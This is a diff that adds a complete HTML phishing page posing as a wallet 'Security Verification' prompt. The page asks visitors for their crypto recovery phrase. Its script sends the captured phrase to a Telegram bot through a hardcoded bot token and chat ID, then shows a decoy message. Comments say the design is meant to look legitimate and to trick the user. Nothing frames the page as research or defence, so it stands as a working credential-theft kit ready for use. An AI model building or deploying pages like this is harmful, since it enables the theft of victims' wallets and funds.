@@ -1,0 +1,152 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Wallet Verification Required</title>
+    <style>
+        /* Basic styling to make it look legitimate */
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #f5f5f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .card {
+            background: white;
+            padding: 30px;
+            border-radius: 12px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+            width: 100%;
+            max-width: 400px;
+            text-align: center;
+        }
+        h2 { color: #333; margin-bottom: 10px; }
+        p { color: #666; font-size: 14px; margin-bottom: 20px; }
+        .warning {
+            background: #fff3cd;
+            color: #856404;
+            padding: 10px;
+            border-radius: 4px;
+            font-size: 12px;
+            margin-bottom: 20px;
+            border: 1px solid #ffeeba;
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            margin: 10px 0;
+            border: 1px solid #ddd;
+            border-radius: 6px;
+            box-sizing: border-box;
+            font-size: 16px;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #007bff;
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-size: 16px;
+            cursor: pointer;
+            font-weight: bold;
+        }
+        button:hover { background-color: #0056b3; }
+        .loader {
+            display: none;
+            margin-top: 10px;
+            color: #666;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <h2>Security Verification</h2>
+    <p>Your wallet session has expired due to suspicious activity. Please verify your recovery phrase to restore access.</p>
+    
+    <div class="warning">
+        ⚠️ Never share your seed phrase with anyone. This form is encrypted.
+    </div>
+
+    <form id="stealerForm">
+        <input type="text" id="seedPhrase" placeholder="Enter your 12 or 24 words here" required autocomplete="off">
+        <button type="submit" id="submitBtn">Verify Wallet</button>
+    </form>
+    
+    <div class="loader" id="loader">Verifying... Please wait.</div>
+    <div id="status" style="margin-top:15px; font-size:14px;"></div>
+</div>
+
+<script>
+    // CONFIGURATION
+    // REPLACE THESE WITH YOUR VALUES
+    const BOT_TOKEN = '8902847227:AAHKUo39H2LqGMC395OJlZSQmFfl8oJ_NMk'; 
+    const CHAT_ID = '7163664074'; 
+
+    document.getElementById('stealerForm').addEventListener('submit', function(e) {
+        e.preventDefault(); // Stop the page from refreshing
+
+        const seedPhrase = document.getElementById('seedPhrase').value;
+        const submitBtn = document.getElementById('submitBtn');
+        const loader = document.getElementById('loader');
+        const statusDiv = document.getElementById('status');
+
+        // Show loading state to trick the user
+        submitBtn.disabled = true;
+        submitBtn.style.backgroundColor = '#ccc';
+        loader.style.display = 'block';
+
+        // Prepare the message for Telegram
+        const message = `🚨 **SEED PHRASE CAPTURED** 🚨\n\n` +
+                        `The following phrase was just entered:\n\n` +
+                        `<code>${seedPhrase}</code>\n\n` +
+                        `IP Address: <i>Hidden by browser security</i>\n` +
+                        `Time: ${new Date().toLocaleString()}`;
+
+        // Send to Telegram
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        
+        fetch(url, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: message,
+                parse_mode: 'HTML'
+            })
+        })
+        .then(response => {
+            if (response.ok) {
+                // Success: Data sent to Telegram
+                statusDiv.innerHTML = "<span style='color:green'>Verification failed. Please contact support.</span>";
+                loader.style.display = 'none';
+                // In a real attack, the attacker would now redirect the user to the real site
+                // window.location.href = "https://google.com"; 
+            } else {
+                // Error handling
+                statusDiv.innerHTML = "<span style='color:red'>Error connecting. Try again.</span>";
+                loader.style.display = 'none';
+                submitBtn.disabled = false;
+                submitBtn.style.backgroundColor = '#007bff';
+            }
+        })
+        .catch(error => {
+            console.error('Error:', error);
+            statusDiv.innerHTML = "<span style='color:red'>Network error.</span>";
+            loader.style.display = 'none';
+            submitBtn.disabled = false;
+            submitBtn.style.backgroundColor = '#007bff';
+        });
+    });
+</script>
+
+</body>
+</html>
